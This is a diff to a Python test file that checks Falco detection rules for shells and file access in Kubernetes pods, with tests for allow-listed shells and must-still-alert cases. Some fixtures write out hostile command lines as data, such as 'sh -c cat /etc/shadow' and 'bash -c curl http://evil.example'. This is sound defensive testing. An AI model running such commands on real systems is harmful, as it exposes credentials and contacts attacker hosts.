@@ -13,7 +13,8 @@ and this project never installs anything onto the orchestrator's k3d cluster fro
 block). This module parses the actual condition strings out of rules.yaml and evaluates them
 with a small, purpose-built translator (Falco's condition syntax is a small enough subset
 here -- `and`/`or`/`not`, `=` against a quoted string or a bare integer, `startswith`,
-`in (...)`, parentheses, and the four stock-macro names this file's rules reference) rather
+`contains`, `in (...)`, parentheses, and the four stock-macro names this file's rules
+reference) rather
 than a second, hand-maintained copy of the boolean
 logic, so a future edit to rules.yaml (e.g. widening the allowed path list) is exercised by
 these same tests without also having to update a duplicate. It proves the *rule conditions*
@@ -75,6 +76,7 @@ def _translate(condition: str, lists: dict[str, list[str]]) -> str:
     text = condition
     text = re.sub(r"(\b[\w.]+\b)\s+in\s+\(([^()]*)\)", lambda m: _in_list_sub(m, lists), text)
     text = re.sub(r"(\b[\w.]+\b)\s+startswith\s+(\"[^\"]*\")", r"_startswith(\1, \2)", text)
+    text = re.sub(r"(\b[\w.]+\b)\s+contains\s+(\"[^\"]*\")", r"_contains(\1, \2)", text)
     text = re.sub(r"(\b[\w.]+\b)\s=\s(\"[^\"]*\"|-?\d+)", r"\1 == \2", text)
     for name, repl in _STOCK_MACROS.items():
         text = re.sub(rf"\b{name}\b", repl, text)
@@ -102,6 +104,7 @@ def compile_condition(condition: str, macros: dict[str, str], lists: dict[str, l
         env = {
             "E": event,
             "_startswith": lambda s, p: bool(s) and str(s).startswith(p),
+            "_contains": lambda s, p: bool(s) and p in str(s),
             "_cls": lambda e: e.get("class"),
         }
         return bool(eval(code, {"__builtins__": {}}, env))  # noqa: S307 - own repo file, not untrusted input
@@ -237,3 +240,105 @@ def test_non_tty_shell_rule_ignores_the_compiler_pod_to_avoid_double_alerting() 
     # The compiler pod already has its own unconditional (tty or not) CRITICAL rule above.
     match = _rule_matcher("Non-interactive shell spawned in the app namespace")
     assert not match({**COMPILER_POD, "class": "spawn", "proc.name": "sh", "proc.tty": 0})
+
+
+# --- known-legitimate non-interactive shells: excluded by pod identity AND exact command
+# line, never by pod alone, so an unexpected shell in the same pod still raises the rule -----
+
+VALKEY_POD = {"k8s.ns.name": "secrag", "k8s.pod.name": "valkey-6f7c9d-abcde"}
+ROLES_JOB_POD = {"k8s.ns.name": "secrag", "k8s.pod.name": "roles-7f9c2-abcde"}
+
+
+def test_non_tty_shell_rule_ignores_the_valkey_container_entrypoint() -> None:
+    # deploy/k8s/base/services/valkey.yaml's command: ["sh", "-c", 'exec valkey-server ...'].
+    match = _rule_matcher("Non-interactive shell spawned in the app namespace")
+    planted = {
+        **VALKEY_POD,
+        "class": "spawn",
+        "proc.name": "sh",
+        "proc.tty": 0,
+        "proc.cmdline": (
+            'sh -c exec valkey-server --requirepass "$VALKEY_PASSWORD" ' '--save "" --appendonly no'
+        ),
+    }
+    assert not match(planted)
+
+
+def test_non_tty_shell_rule_ignores_the_valkey_readiness_probe() -> None:
+    # Same file's readinessProbe.exec.command: ["sh", "-c", "valkey-cli ... ping | grep -q PONG"],
+    # run every periodSeconds: 10.
+    match = _rule_matcher("Non-interactive shell spawned in the app namespace")
+    planted = {
+        **VALKEY_POD,
+        "class": "spawn",
+        "proc.name": "sh",
+        "proc.tty": 0,
+        "proc.cmdline": 'sh -c valkey-cli -a "$VALKEY_PASSWORD" ping | grep -q PONG',
+    }
+    assert not match(planted)
+
+
+def test_non_tty_shell_rule_still_fires_on_an_unexpected_shell_in_the_valkey_pod() -> None:
+    # The allow-list is command-exact, not pod-wide: a different command in the same pod
+    # must still raise the rule.
+    match = _rule_matcher("Non-interactive shell spawned in the app namespace")
+    planted = {
+        **VALKEY_POD,
+        "class": "spawn",
+        "proc.name": "sh",
+        "proc.tty": 0,
+        "proc.cmdline": "sh -c cat /etc/shadow",
+    }
+    assert match(planted)
+
+
+def test_non_tty_shell_rule_ignores_the_roles_job_script_run() -> None:
+    # deploy/k8s/base/jobs/roles-job.yaml's command: ["bash", "/secrag/scripts/db/apply_roles.sh"].
+    match = _rule_matcher("Non-interactive shell spawned in the app namespace")
+    planted = {
+        **ROLES_JOB_POD,
+        "class": "spawn",
+        "proc.name": "bash",
+        "proc.tty": 0,
+        "proc.cmdline": "bash /secrag/scripts/db/apply_roles.sh",
+    }
+    assert not match(planted)
+
+
+def test_non_tty_shell_rule_still_fires_on_an_unexpected_shell_in_the_roles_pod() -> None:
+    match = _rule_matcher("Non-interactive shell spawned in the app namespace")
+    planted = {
+        **ROLES_JOB_POD,
+        "class": "spawn",
+        "proc.name": "bash",
+        "proc.tty": 0,
+        "proc.cmdline": "bash -c curl http://evil.example",
+    }
+    assert match(planted)
+
+
+# --- the /work allow-list also covers a Debian-based TeX Live's normal runtime reads -------
+
+
+def test_open_rule_allows_the_debian_texmf_layout_and_localtime() -> None:
+    match = _rule_matcher("File opened outside /work in the LaTeX compiler pod")
+    fmt_file = {
+        **COMPILER_POD,
+        "class": "open_read",
+        "fd.name": "/var/lib/texmf/web2c/pdftex/pdflatex.fmt",
+    }
+    assert not match(fmt_file)
+    assert not match({**COMPILER_POD, "class": "open_read", "fd.name": "/etc/localtime"})
+
+
+def test_open_rule_allows_name_resolution_files_read_only() -> None:
+    match = _rule_matcher("File opened outside /work in the LaTeX compiler pod")
+    for path in ("/etc/passwd", "/etc/group", "/etc/nsswitch.conf"):
+        assert not match({**COMPILER_POD, "class": "open_read", "fd.name": path})
+
+
+def test_open_rule_still_flags_a_write_to_a_name_resolution_file() -> None:
+    # Read-only allow-list: a WRITE to one of those files stays a CRITICAL even in the
+    # compiler pod.
+    match = _rule_matcher("File opened outside /work in the LaTeX compiler pod")
+    assert match({**COMPILER_POD, "class": "open_write", "fd.name": "/etc/passwd"})
